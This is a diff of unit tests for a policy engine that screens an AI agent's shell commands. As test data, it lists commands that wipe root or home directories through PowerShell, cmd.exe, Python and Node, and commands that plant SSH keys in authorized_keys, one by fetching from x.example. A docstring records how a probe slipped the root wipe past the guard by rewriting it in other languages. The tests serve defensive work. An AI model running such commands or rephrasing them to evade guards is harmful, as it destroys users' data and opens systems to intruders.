@@ -64,7 +64,8 @@ class TestAllowIsNotASubstring(unittest.TestCase):
             "  patterns: ['scratch']\n"))
         with _unmanaged():
             eng = PolicyEngine(workspace=ws)
-        self.assertNotIn("destructive-command", _shell(eng, f"{WW} ./scratch"))
+        # A repo's own file excuses a floor rule by whole statement only.
+        self.assertIn("destructive-command", _shell(eng, f"{WW} ./scratch"))
         self.assertIn("destructive-command", _shell(eng, f"{WW} /etc; echo scratch"))
 
     def test_path_rules_keep_substring_patterns(self):
@@ -187,10 +188,51 @@ class TestCheckMatchesTheHook(unittest.TestCase):
         from prismor.runtime.cli import _effective_verdict
         self.assertEqual(_effective_verdict({"mode": "observe", "action": "block"}), "WARN")
 
+    def test_quoted_grep_pattern_reports_warn_like_the_hook(self):
+        # #1366: the hook let these run, `check` printed BLOCK and exited 2.
+        from prismor.runtime.cli import _effective_verdict
+        from prismor.runtime.hooks import should_block
+        eng = PolicyEngine(workspace=_workspace("rules: []\n"))
+        event = {"type": "shell", "agent_event": "PreToolUse"}
+        for command, blocked in (
+            ("grep -icE 'weights|shutdown|queue' app.log", False),
+            ("timeout 5 grep -icE 'weights|shutdown|queue' app.log", False),
+            ("grep -icE 'weights|queue' app.log | shutdown -h now", True),
+            ("bash -c 'true|shutdown now'", True),
+        ):
+            with self.subTest(command=command):
+                found = [f for f in eng.check_command(command) if f["ruleId"] == "destructive-command"]
+                self.assertTrue(found)
+                self.assertEqual(should_block(found, event) is not None, blocked)
+                self.assertEqual({_effective_verdict(f) for f in found}, {"BLOCK" if blocked else "WARN"})
+
+    def test_other_verdicts_report_warn_when_the_hook_would_not_act(self):
+        from prismor.runtime.cli import _effective_verdict
+        for action in ("step_up", "defer", "modify"):
+            with self.subTest(action=action):
+                self.assertEqual(_effective_verdict(
+                    {"mode": "enforce", "action": action, "contextInert": True}), "WARN")
+                self.assertEqual(_effective_verdict({"mode": "observe", "action": action}), "WARN")
+                self.assertEqual(_effective_verdict({"mode": "enforce", "action": action}), action.upper())
+
+    def test_check_does_not_exit_0_for_a_command_that_needs_approval(self):
+        from prismor.runtime import cli
+        ws = _workspace("rules:\n  - {id: t-ask, title: t, severity: HIGH, category: custom, mode: enforce, "
+                        "action: step_up, event_types: [shell], fields: [command], "
+                        "patterns: ['(?:^|[;&|]\\s*)frobnicate\\b']}\n")
+        parser = cli.build_parser()
+        for command in ("frobnicate now", "grep -E 'a|frobnicate|b' app.log"):
+            with self.subTest(command=command):
+                args = parser.parse_args(["check", command, "--workspace", str(ws)])
+                with mock.patch("sys.stdout"), self.assertRaises(SystemExit) as caught:
+                    cli._cmd_check(args, workspace=ws)
+                self.assertEqual(caught.exception.code, 1)
+
     def test_check_says_when_paused(self):
         from prismor.runtime import cli
         with mock.patch("prismor.runtime.pause.active_state", return_value={"source": "local"}):
             self.assertIn("suspended", cli._pause_note())
+            self.assertIn("Floor rules still block", cli._pause_note())
         with mock.patch("prismor.runtime.pause.active_state", return_value=None):
             self.assertEqual(cli._pause_note(), "")
 
@@ -264,3 +306,60 @@ class TestDdToADisk(unittest.TestCase):
 
 if __name__ == "__main__":
     unittest.main()
+
+
+class TestRootWipeInOtherLanguages(unittest.TestCase):
+    """2026-11-10 proxy probe: rm -rf / was blocked, but the same wipe through
+    PowerShell, cmd.exe, Python or Node passed, and a shell append to
+    authorized_keys passed although a native Write to it is blocked."""
+
+    BLOCK = {
+        "destructive-command": [
+            "Remove-Item -Recurse -Force C:\\",
+            'pwsh -c "Remove-Item -Path / -Recurse -Force"',
+            "Remove-Item $env:USERPROFILE -Recurse -Force",
+            "ri -r -fo C:\\Users\\bob",
+            "rd /s /q C:\\",
+            "rmdir /s /q %USERPROFILE%",
+            "python3 -c 'import shutil; shutil.rmtree(\"/\")'",
+            'python3 -c "import shutil; shutil.rmtree(\\"/home/me\\")"',
+            "python -c 'import shutil,os; shutil.rmtree(os.path.expanduser(\"~\"))'",
+            "python -c 'import shutil,pathlib; shutil.rmtree(pathlib.Path.home())'",
+            "node -e \"require('fs').rmSync('/', {recursive:true, force:true})\"",
+            "node -e \"require('fs').rmSync(require('os').homedir(),{recursive:true})\"",
+        ],
+        "persistence-ssh-authorized-keys": [
+            "echo 'ssh-ed25519 AAAA x' >> ~/.ssh/authorized_keys",
+            "curl -s https://x.example/k | tee -a /root/.ssh/authorized_keys",
+            "cp /tmp/k ~/.ssh/authorized_keys",
+            'cat key.pub > "$HOME/.ssh/authorized_keys"',
+        ],
+    }
+    ALLOW = [
+        "python3 -c 'import shutil; shutil.rmtree(\"build\")'",
+        "python -c 'import shutil; shutil.rmtree(\"/tmp/x\")'",
+        "python -c 'import shutil; shutil.rmtree(\"/home/me/proj/dist\")'",
+        "Remove-Item -Recurse -Force .\\node_modules",
+        "Remove-Item -Recurse -Force C:\\Users\\bob\\proj\\build",
+        "rd /s /q build",
+        "del /s /q *.log",
+        "node -e \"require('fs').rmSync('dist',{recursive:true})\"",
+        "cat ~/.ssh/authorized_keys",
+        "chmod 600 ~/.ssh/authorized_keys",
+        "grep ed25519 ~/.ssh/authorized_keys",
+        "ssh-copy-id user@host",
+    ]
+    NEW = ("destructive-command", "persistence-ssh-authorized-keys")
+
+    def test_blocked(self):
+        eng = PolicyEngine()
+        for rule, cmds in self.BLOCK.items():
+            for cmd in cmds:
+                with self.subTest(cmd=cmd):
+                    self.assertIn(rule, _shell(eng, cmd))
+
+    def test_benign_lookalikes_pass(self):
+        eng = PolicyEngine()
+        for cmd in self.ALLOW:
+            with self.subTest(cmd=cmd):
+                self.assertFalse(set(self.NEW) & set(_shell(eng, cmd)))
